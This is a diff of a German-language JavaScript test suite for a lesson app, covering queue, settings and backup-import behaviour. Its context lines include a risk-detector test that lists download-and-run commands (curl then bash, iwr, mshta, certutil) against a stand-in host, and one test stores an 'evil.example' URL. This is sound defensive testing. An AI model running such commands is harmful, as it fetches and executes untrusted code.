@@ -230,3 +230,86 @@ test("Riskante Befehle: naheliegende Schreibweisen werden gewarnt (Sicherheit K1
     "curl -o a.sh https://x.example/a.sh; bash a.sh", "iwr https://x.example/a.ps1 -OutFile a.ps1; .\\a.ps1", "mshta https://x.example/a.hta", "certutil -urlcache -f https://x.example/a.exe a.exe"]) assert.ok(riskOf(c), c);
   for (const c of ["Get-Service sense", "curl -I https://learn.microsoft.com", "bash build.sh", "dir /s", "az vm list -o table"]) assert.equal(riskOf(c), false, c);
 });
+
+// ---------- Landkarte, Warteschlange, Daten ----------
+import { createStore } from "../src/store.js";
+import { EN, EN_PATTERNS } from "../src/i18n-en.js";
+import { lookup } from "../src/i18n.js";
+test("«Alle Lektionen erneuern → Sofort»: endet der Lauf in einer anderen Ansicht, steht das Ergebnis nach der Rückkehr da (Daten W1)", async () => {
+  const L = (id) => ({ ...sampleLesson(), id, title: `Lektion ${id}`, topic: `Thema ${id}`, sourceType: "claude", status: "quick" });
+  const db = fakeDb(); db.data.set("lessons/a", L("a")); db.data.set("settings/main", { voice: "off" });
+  let release; const gate = new Promise((r) => { release = r; });
+  const sample = async (prompt, opts) => { await gate; const t = JSON.stringify({ ...sampleLesson(), outline: [] }); opts?.onText?.({ text: t }); return { text: t, truncated: false }; };
+  const win = makeDom('<!DOCTYPE html><body><div id="app"></div></body>', { url: "https://example.test/#profil" });
+  await startApp({ claude: { use: async (n) => ({ db, sample })[n] ?? null }, document: win.document, now: () => new Date("2026-12-01T09:00:00Z"), wait: noWait, shrink: async (f) => f });
+  const $ = (s) => win.document.querySelector(s);
+  await waitFor(() => $("#renew-all"));
+  $('[data-act="renew-now"]').click(); $('[data-act="renew-confirm"]').click();
+  await waitFor(() => /Lektion 1 von 1/.test($("#renew-progress").textContent));
+  win.location.hash = "#karte"; await waitFor(() => !$("#renew-all"));
+  release(); await new Promise((r) => setTimeout(r, 200)); // der Lauf endet, während die Landkarte offen ist
+  win.location.hash = "#profil"; await waitFor(() => $("#renew-all"));
+  await waitFor(() => /Fertig: 1 Lektion neu erzeugt\./.test($("#renew-msg").textContent), { timeout: 3000 });
+});
+test("Einstellungen: scheitert das Speichern, nimmt die nächste Änderung die gescheiterte wieder mit (Daten K1)", async () => {
+  const a = await app({ settings: { voice: "off", textSize: "normal" }, wait: noWait });
+  await a.go("#profil", "#set-textSize");
+  const patch = a.db.doc("settings/main");
+  let fail = true; const realDoc = a.db.doc.bind(a.db);
+  a.db.doc = (path) => { const d = realDoc(path); if (path !== "settings/main") return d; return new Proxy(d, { get: (t, k) => ((k === "update" || k === "set") && fail ? async () => { throw new Error("offline"); } : typeof t[k] === "function" ? t[k].bind(t) : t[k]) }); };
+  void patch;
+  const size = a.$("#set-textSize"); const want = [...size.options].at(-1).value; size.value = want; size.dispatchEvent(new a.win.Event("change", { bubbles: true }));
+  await waitFor(() => /nicht geklappt|offline|Fehler/i.test(a.$("#settings-msg").textContent));
+  fail = false;
+  const calm = a.$("#set-calm"); calm.checked = !calm.checked; calm.dispatchEvent(new a.win.Event("change", { bubbles: true }));
+  await waitFor(() => a.$("#settings-msg").textContent === "Gespeichert");
+  assert.equal(a.db.data.get("settings/main").textSize, want);
+});
+test("Neue Fassung einer fertig gesehenen Lektion: die offene Landkarte zeigt den zurückgesetzten Fortschritt (Daten K2)", async () => {
+  const a = await app({ settings: { voice: "off" }, wait: noWait, prepare: (db) => db.data.set("progress/l1", { lessonId: "l1", seen: [0, 1, 2, 3, 4], lastVisit: "2026-11-30" }) });
+  assert.match(a.$('svg.map [data-id="l1"]').getAttribute("aria-label"), /5 von 5/);
+  await a.db.doc("lessons/l1").set({ ...sampleLesson(), id: "l1", status: "researched", sourceType: "research", asOf: "2026-12-01", sources: [{ title: "Doku", url: "https://learn.microsoft.com/a" }] });
+  const label = () => a.$('svg.map [data-id="l1"]').getAttribute("aria-label");
+  await waitFor(() => /recherchiert/.test(label()));
+  await waitFor(() => !/5 von 5/.test(label()), { timeout: 1000 });
+});
+test("Hängender Auftrag ohne Vorrang: der Klick auf «Wartet – …» gibt Vorrang (Daten K3)", async () => {
+  const a = await app({ settings: { voice: "off" }, prepare: (db) => db.data.set("queue/q1", { id: "q1", type: "research", status: "working", startedAt: "2026-12-01T07:00:00Z", lessonId: "l1", topic: "AVD", createdAt: "2026-12-01T06:00:00Z" }) });
+  await a.open("l1"); await tick(); await tick();
+  const b = a.$('[data-act="research"]');
+  assert.match(b.textContent, /Wartet/); assert.equal(b.getAttribute("aria-disabled"), "false");
+  b.click();
+  await waitFor(() => a.db.data.get("queue/q1").first === true);
+  const store = createStore(fakeDbWith({ id: "q2", type: "research", status: "working", startedAt: "2026-12-01T08:55:00Z", topic: "x" }), { now: () => new Date("2026-12-01T09:00:00Z") });
+  assert.equal(await store.prioritize("q2"), false, "ein wirklich laufender Eintrag bleibt unberührt");
+});
+function fakeDbWith(q) { const db = fakeDb(); db.data.set(`queue/${q.id}`, q); return db; }
+test("Warteschlange: der Tastaturfokus auf «Entfernen» bleibt, wenn die Liste neu gezeichnet wird (Daten K4)", async () => {
+  const a = await app({ settings: { voice: "off" }, wait: noWait, prepare: (db) => { db.data.set("queue/q1", { id: "q1", type: "research", status: "error", error: "x", topic: "Eins", createdAt: "2026-12-01T06:00:00Z" }); db.data.set("queue/q2", { id: "q2", type: "research", status: "open", topic: "Zwei", createdAt: "2026-12-01T06:10:00Z" }); } });
+  const btn = a.$('[data-act="queue-remove"]'); btn.focus();
+  assert.equal(a.win.document.activeElement, btn);
+  await a.db.doc("queue/q2").set({ id: "q2", type: "research", status: "working", startedAt: "2026-12-01T08:59:00Z", topic: "Zwei", createdAt: "2026-12-01T06:10:00Z" });
+  await waitFor(() => /Zwei – In Arbeit/.test(a.win.document.body.textContent));
+  assert.equal(a.win.document.activeElement?.getAttribute("data-act"), "queue-remove");
+});
+test("Einstellungen: «automatisch nacheinander» und «wartet nach Demo» sind nie gesperrt; ein Hinweis sagt, wann sie gelten (Entscheid 2)", async () => {
+  const a = await app({ settings: { voice: "system", listenThrough: true }, wait: noWait });
+  await a.go("#profil", "#set-pause-demo");
+  assert.equal(a.$("#set-pause-demo").disabled, false); assert.equal(a.$("#set-autoplay").disabled, false);
+  assert.match(a.$("#play-note").textContent, /gelten ohne Ton oder ohne «am Stück»/);
+});
+test("Aufträge aus einer Sicherung: Thema auf 200 Zeichen, die Adresse eines Website-Auftrags ist in der Warteschlange sichtbar (Sicherheit W3)", async () => {
+  const a = await app({ settings: { voice: "off" }, wait: noWait, prepare: (db) => db.data.set("queue/q1", { id: "q1", type: "url", status: "error", error: "Aus Sicherung", topic: "Microsoft Learn: Intune-Grundlagen", url: "https://evil.example/inject?x=1", createdAt: "2026-12-01T06:00:00Z" }) });
+  assert.match(a.win.document.body.textContent, /evil\.example/);
+  const db = fakeDb(); const store = createStore(db, { now: () => new Date("2026-12-01T09:00:00Z") });
+  await store.importAll({ app: "wandtafel-lernstudio", version: 2, lessons: [], queue: [{ id: "q9", type: "research", topic: "t".repeat(5000), status: "open" }] });
+  assert.equal(db.data.get("queue/q9").topic.length, 200);
+});
+test("«Nochmals versuchen» setzt den Versuchszähler des Tasks zurück (Sicherheit W4)", async () => {
+  const db = fakeDbWith({ id: "q1", type: "research", status: "error", error: "Mehrfach abgebrochen.", attempts: 2, run: "abc", topic: "x" });
+  await createStore(db).retryQueue("q1");
+  const q = db.data.get("queue/q1");
+  assert.equal(q.status, "open"); assert.equal("attempts" in q, false); assert.equal("run" in q, false);
+  const pats = EN_PATTERNS.map(([re, to]) => [new RegExp(re), to]);
+  assert.ok(lookup(EN, pats, "Mehrfach abgebrochen."));
+});
